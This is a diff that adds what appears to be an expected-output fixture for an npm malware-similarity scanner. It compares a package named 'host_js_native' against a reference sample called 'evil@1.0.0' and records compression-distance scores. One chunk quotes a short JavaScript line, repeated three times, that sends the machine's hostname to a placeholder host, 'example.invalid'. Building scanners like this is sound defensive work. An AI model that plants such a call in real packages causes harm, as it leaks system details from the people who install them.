@@ -1,0 +1,21 @@
+{
+  "package": "host_js_native",
+  "version": "1.0.0",
+  "score": 0.8535,
+  "score_raw": 0.8535,
+  "score_view": "raw",
+  "ignored_small_norm_chunks": 1,
+  "threshold": 0.7000,
+  "flagged": false,
+  "seconds": 0.0032,
+  "matched_packages": [
+    { "package": "evil@1.0.0", "group": "groupA", "ncd": 0.8535, "chunks": 2 }
+  ],
+  "chunks": [
+    { "file": "index.js", "kind": "js", "start": 0, "ncd": 0.8535, "threshold": 0.7000, "flagged": false, "match": { "file": "groupA/evil@1.0.0/index.js", "package": "evil@1.0.0", "start": 0 }, "text": "const os = require('os');\nrequire('https').get('https://example.invalid/?h=' + os.hostname());\n// a comment that makes this chunk long enough to count in the package score\nconst os = require('os');\nrequire('https').get('https://example.invalid/?h=' + os.hostname());\n// a comment that makes this chunk long enough to count in the package score\nconst os = require('os');\nrequire('https').get('https://example.invalid/?h=' + os.hostname());\n// a comment that makes this chunk long enough to count in the package score\n" },
+    { "file": "package.json", "kind": "install_script", "start": 0, "ncd": 1.0000, "threshold": 0.5000, "flagged": false, "match": { "file": "groupA/evil@1.0.0/index.js", "package": "evil@1.0.0", "start": 0 }, "text": "node-gyp rebuild\n" }
+  ],
+  "normalized_chunks": [
+    { "file": "index.js", "start": 0, "length": 150, "ncd": 0.7812, "match": "groupA/evil@1.0.0/index.js", "threshold": 0.6500, "flagged": false, "ignored": true }
+  ]
+}
